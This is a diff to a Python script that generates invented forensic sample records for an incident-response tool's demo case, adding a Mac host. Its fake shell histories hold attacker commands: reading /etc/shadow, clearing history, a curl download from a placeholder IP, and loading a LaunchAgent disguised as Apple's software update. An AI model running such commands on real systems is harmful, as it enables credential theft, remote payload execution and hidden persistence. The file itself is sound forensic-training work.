@@ -1,9 +1,10 @@
-"""Write samples/: made-up VPN, Linux, vCenter and engagement records that go beside the tool's own sample case
+"""Write samples/: made-up VPN, Linux, Mac, vCenter and engagement records that go beside the tool's own sample case
 (IR-2026-045), so the demo shows the screens that read them. The line forms are those the tool's tests use; names are
 invented and addresses are documentation space. They agree with the case: the intrusion begins with a download on WEB-01,
 not at the VPN, and the server that is used against the virtual machines is DB-02, after it was taken over.
 """
-import csv, hashlib, io, json, re, shutil
+import csv, hashlib, io, json, plistlib, re, shutil
+from datetime import datetime
 from pathlib import Path
 
 OUT = Path(__file__).resolve().parent / "samples"
@@ -29,7 +30,7 @@ def linux():
             iso("09:56:31", f"Accepted password for deploy from {DB02} port 58322 ssh2"),
             iso("09:57:04", "  deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/bash", "sudo[2214]")]) + "\n",
         "home/deploy/.bash_history": "\n".join(["#1777708560", "systemctl status nginx", "#1777715840", "cat /etc/shadow", "#1777715895",
-            "tar czf /tmp/site.tgz /srv/app/config", "#1777715960", "history -c"]) + "\n",
+            "tar czf /tmp/site.tgz /srv/app/config", "#1777715950", "ssh deploy@192.0.2.50", "#1777716250", "history -c"]) + "\n",
         "etc/crontab": "17 * * * * root cd / && run-parts --report /etc/cron.hourly\n",
         "etc/passwd": "root:x:0:0:root:/root:/bin/bash\ndeploy:x:1000:1000::/home/deploy:/bin/bash\n",
         "etc/timezone": "Etc/UTC\n"}
@@ -51,6 +52,34 @@ def app01():
     given = [("live:host", host), ("live:processes", running), ("live:tcp", tcp), ("live:udp", head), ("live:modules", modules), ("live:sysmodules", "ext4\nnf_tables\nvirtio_net"), ("live:journal", journal),
              ("live:suid", "/usr/bin/mount\n/usr/bin/passwd\n/usr/bin/su\n/usr/bin/sudo"), *(("file:/" + n, text) for n, text in linux().items()), ("file:/etc/hostname", "app-01\n"), ("live:end", "older_logs 0")]
     return "AFA-LINUX 1 1.1.0\n" + "".join(f"S text {n}\n" + "".join(f"|{x}\n" for x in text.splitlines()) + "E read \n" for n, text in given) + f"Z {len(given)}\n"
+
+def mac01():
+    """The Mac that the operations team works on, as AFA's own collector for Macs brings it. In the morning its owner went from it to the
+    Linux server. Two hours later somebody came back the same way with the same password, and left a program there that calls itself Apple's."""
+    at = lambda t: int(datetime.fromisoformat(D + t + "+00:00").timestamp())                    # noqa: E731
+    owner, drop = "/Users/deploy", "/Users/Shared/.cache/updated"
+    entry, redis = f"{owner}/Library/LaunchAgents/com.apple.softwareupdate.check.plist", "/opt/homebrew/opt/redis/bin/redis-server"
+    host = "\n".join([f"at {D}10:52:30Z", f"now {at('10:52:30')}", "uid 0", "self 5120", "days 30", "system Darwin 25.6.0 arm64", "release macOS 26.7.3 (25G342)", f"boot {at('05:48:10')}",
+                      "sip System Integrity Protection status: enabled.", "gatekeeper assessments enabled", "fulldisk no"])
+    procs = [(1, 0, 0, "05:48:10", "/sbin/launchd", ""), (152, 1, 0, "05:48:21", "/usr/libexec/logd", ""), (388, 1, 88, "05:48:33", "/System/Library/PrivateFrameworks/SkyLight.framework/Versions/A/Resources/WindowServer", " -daemon"),
+             (611, 1, 501, "05:49:02", redis, " 127.0.0.1:6379"), (702, 1, 501, "05:51:40", "/System/Applications/Utilities/Terminal.app/Contents/MacOS/Terminal", ""), (733, 702, 501, "05:51:44", "/bin/zsh", " -l"),
+             (4391, 1, 0, "09:59:58", "/usr/libexec/sshd-session", " -R"), (4410, 1, 501, "10:01:35", drop, " -q")]
+    programs = "\n".join(f"{pid:5} {up:5} {uid:5} Sat May  2 {t} 2026     {exe}{more}" for pid, up, uid, t, exe, more in procs)
+    files = "\n".join(f"p{pid}\nftxt\nn{exe}\nftxt\nn/usr/lib/dyld" for pid, _, _, _, exe, _ in procs)
+    sockets = "\n".join([f"p1\nclaunchd\nu0\nf12\ntIPv4\nPTCP\nn*:22\nTST=LISTEN", "p611\ncredis-server\nu501\nf6\ntIPv4\nPTCP\nn127.0.0.1:6379\nTST=LISTEN",
+                         "p4410\ncupdated\nu501\nf5\ntIPv4\nPTCP\nn192.0.2.50:52144->203.0.113.45:443\nTST=ESTABLISHED"])
+    signed = "\n".join([f"program {drop}", "Identifier=updated-5555494427", "Signature=adhoc", "holds no", f"program {redis}", "Identifier=redis-server", "Signature=adhoc", "holds no"])
+    accounts = "\n".join(["account root", "uid 0", "home /var/root", "shell /bin/sh", "hidden ", "account deploy", "uid 501", f"home {owner}", "shell /bin/zsh", "hidden ", "creationTime 1738310400", "admins root deploy"])
+    said = lambda t, text: json.dumps({"timezoneName": "", "messageType": "Info", "eventType": "logEvent", "userID": 0, "processImagePath": "/usr/libexec/sshd-session", "processID": 4391, "timestamp": f"2026-05-02 {t}.204113+0000", "eventMessage": text})           # noqa: E731
+    log = "\n".join([said("09:59:12", "Failed password for deploy from 192.0.2.21 port 40108 ssh2"), said("09:59:58", "Accepted password for deploy from 192.0.2.21 port 40112 ssh2"), '{"count":2,"finished":1}'])
+    history = "\n".join(f": {at(t)}:0;{c}" for t, c in (("06:02:11", "brew services list"), ("07:55:02", "ssh deploy@app-01"), ("10:00:48", "mkdir -p /Users/Shared/.cache"), ("10:01:05", f"curl -s http://203.0.113.45/m -o {drop}"),
+                                                          ("10:01:12", f"chmod +x {drop}"), ("10:01:33", f"launchctl load {entry}")))
+    job = lambda label, *words: plistlib.dumps({"Label": label, "ProgramArguments": list(words), "RunAtLoad": True, "KeepAlive": True}).decode()           # noqa: E731
+    given = [("live:host", host), ("live:programs", programs), ("live:files", files), ("live:sockets", sockets), ("live:kexts", ""), ("live:sysext", "0 extension(s)"), ("live:who", "deploy   console      May  2 05:49"), ("live:signatures", signed),
+             ("live:accounts", accounts), ("live:last", "deploy     ttys001                    Sat May  2 2026 05:51   still logged in\ndeploy     console                    Sat May  2 2026 05:49   still logged in"), ("live:background", ""),
+             ("file:/etc/timezone", "Etc/UTC"), ("file:/etc/hostname", "mac-01"), ("live:unified", log), ("live:kept", str(at("00:00:00") - 40 * 86400)), ("file:/Library/LaunchDaemons/homebrew.mxcl.redis.plist", job("homebrew.mxcl.redis", redis, "127.0.0.1:6379")),
+             ("live:hooks", ""), ("live:suid", ""), (f"file:{entry}", job("com.apple.softwareupdate.check", drop, "-q")), (f"file:{owner}/.zsh_history", history), ("live:end", "older_logs 0")]
+    return "AFA-MACOS 1 1.0.0\n" + "".join(f"S text {n}\n" + "".join(f"|{x}\n" for x in text.splitlines()) + "E read \n" for n, text in given) + f"Z {len(given)}\n"
 
 def vcenter():
     def sso(ts, user, ip, kind, code):
@@ -90,10 +119,11 @@ def light_checks(out):
 
 def main():
     shutil.rmtree(OUT, ignore_errors=True)
-    (OUT / "vcenter/vc-01").mkdir(parents=True); (OUT / "vpn").mkdir(); (OUT / "linux").mkdir()
+    (OUT / "vcenter/vc-01").mkdir(parents=True); (OUT / "vpn").mkdir(); (OUT / "linux").mkdir(); (OUT / "macs").mkdir()
     light_checks(OUT / "checks")
     (OUT / "vpn/fw-01.log").write_text(vpn(), encoding="utf-8")
     (OUT / "linux/app-01.afa").write_text(app01(), encoding="utf-8", newline="\n")
+    (OUT / "macs/mac-01.afa").write_text(mac01(), encoding="utf-8", newline="\n")
     log, events = vcenter()
     (OUT / "vcenter/vc-01/audit_events.log").write_text(log, encoding="utf-8")
     (OUT / "vcenter/vc-01/events.csv").write_text(events, encoding="utf-8")
